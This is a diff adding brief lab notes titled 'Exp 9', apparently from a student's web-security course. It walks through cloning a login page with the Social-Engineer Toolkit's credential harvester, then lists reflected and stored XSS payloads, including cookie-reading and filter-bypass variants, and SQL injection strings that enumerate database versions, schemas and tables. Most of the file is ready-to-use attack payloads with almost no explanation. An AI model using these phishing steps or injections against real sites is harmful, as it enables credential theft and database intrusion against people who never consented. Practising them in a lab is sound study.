@@ -1,0 +1,37 @@
+Exp 9:
+
+website clone
+sudo -i
+setoolkit
+1) Social-Engineering Attacks
+2) Website Attack Vectors
+3) Credential Harvester Attack Method 
+4) Site Cloner 
+ Enter the IP address of the attacker’s machine (Kali). 
+Enter the URL of a target website to clone (e.g., http://www.facebook.com).
+Open firefox type <kali_ip> and login dummy credentials
+It will be diaplyed in terminal
+
+Reflected XSS:
+LOw
+<script>alert('XSS Successful!')</script> 
+ <script>alert(document.cookie)</script>
+
+Medium:
+<scr<script>ipt>alert("Your system has been hacked by Launching Relected XSS")</script>
+
+2. Stored XSS:
+LOW:
+<script>alert("You have been hacked")</script>
+Medium:
+Inspect
+<scr<script>ipt>alert("Your system has been hacked by Sarvani")</script>
+
+SQL Injection:
+
+1' OR '1'='1 -- 
+1' UNION SELECT null, version() --  
+1' UNION SELECT null, @@hostname;#
+ ' union select 1,2;#
+ 1' UNION SELECT schema_name, NULL FROM information_schema.schemata --
+1' and 1=1 union select null,table_name from information_schema.tables# 
